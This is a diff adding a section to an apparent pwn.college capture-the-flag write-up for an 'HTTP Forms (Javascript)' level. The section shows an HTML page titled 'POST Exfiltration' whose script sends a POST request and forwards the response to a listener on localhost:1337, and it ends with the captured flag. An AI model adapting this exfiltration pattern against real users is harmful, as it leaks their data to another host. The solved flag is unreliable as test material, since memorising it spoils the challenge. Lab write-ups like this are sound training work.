@@ -672,6 +672,34 @@ And after checking the log i got the flag
 
 ## HTTP Forms (Javascript)
 
-### The flag is
+In this level we need to send a post request with parameters using fetch \
+for that i used the code 
+```
+<!DOCTYPE html>
+<html>
+<head>
+    <title>POST Exfiltration</title>
+</head>
+<body>
 
+<script>
+fetch("http://challenge.localhost/entry", {
+  method: "POST",
+  headers: { "Content-Type": "application/x-www-form-urlencoded" },
+  body: new URLSearchParams({
+    flag: "tregqyex",
+    access: "fojfmulq",
+    auth_pass: "ebwuwylj"
+  })
+})
+  .then(response => response.text())
+  .then(realFlag => {
+    window.location = "http://localhost:1337/?flag=" + realFlag;
+  });
+</script>
 
+</body>
+</html>
+```
+
+### The flag is pwn.college{M08f3bb4CzcWaBSo_igBPRXu8u0.0VOxATNxwiM3UDNwIzW}
